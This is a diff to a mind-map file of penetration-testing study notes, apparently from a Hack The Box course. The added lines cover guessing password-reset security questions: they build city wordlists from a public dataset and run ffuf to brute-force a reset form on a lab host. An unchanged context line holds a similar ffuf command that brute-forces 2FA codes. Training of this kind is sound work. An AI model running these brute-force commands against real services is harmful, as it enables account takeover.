@@ -1591,7 +1591,15 @@
 <node TEXT="Brute-Forcing 2FA Codes" ID="ID_1557423220" CREATED="1798605339145" MODIFIED="1798605340571">
 <node TEXT="starkiller9000000@htb[/htb]$ ffuf -w ./tokens.txt -u http://bf_2fa.htb/2fa.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -b &quot;PHPSESSID=fpfcm5b8dh1ibfa7idg0he7l93&quot; -d &quot;otp=FUZZ&quot; -fr &quot;Invalid 2FA Code&quot;" ID="ID_625249280" CREATED="1798616243426" MODIFIED="1798616244810"/>
 </node>
-<node TEXT="Vulnerable Password Reset" ID="ID_1567849184" CREATED="1798619227809" MODIFIED="1798619229496"/>
+<node TEXT="Vulnerable Password Reset" ID="ID_1567849184" CREATED="1798619227809" MODIFIED="1798619229496">
+<node TEXT="Guessable Password Reset Questions" ID="ID_1125067063" CREATED="1798707124692" MODIFIED="1798707125876">
+<node TEXT="https://github.com/datasets/world-cities/blob/main/data/world-cities.csv" ID="ID_1574774455" CREATED="1798707134779" MODIFIED="1798707136036"/>
+<node TEXT="starkiller9000000@htb[/htb]$ cat world-cities.csv | cut -d &apos;,&apos; -f1 &gt; city_wordlist.txt&#xa;&#xa;starkiller9000000@htb[/htb]$ wc -l city_wordlist.txt" ID="ID_1238966455" CREATED="1798707461108" MODIFIED="1798707461658">
+<node TEXT="starkiller9000000@htb[/htb]$ cat world-cities.csv | grep Germany | cut -d &apos;,&apos; -f1 &gt; german_cities.txt&#xa;&#xa;starkiller9000000@htb[/htb]$ wc -l german_cities.txt" ID="ID_796891942" CREATED="1798707513237" MODIFIED="1798707515304"/>
+</node>
+<node TEXT="ffuf -w ./city_wordlist.txt -u http://pwreset.htb/security_question.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -b &quot;PHPSESSID=39b54j201u3rhu4tab1pvdb4pv&quot; -d &quot;security_response=FUZZ&quot; -fr &quot;Incorrect response.&quot;" ID="ID_1096430279" CREATED="1798707478514" MODIFIED="1798707480182"/>
+</node>
+</node>
 </node>
 </node>
 </map>
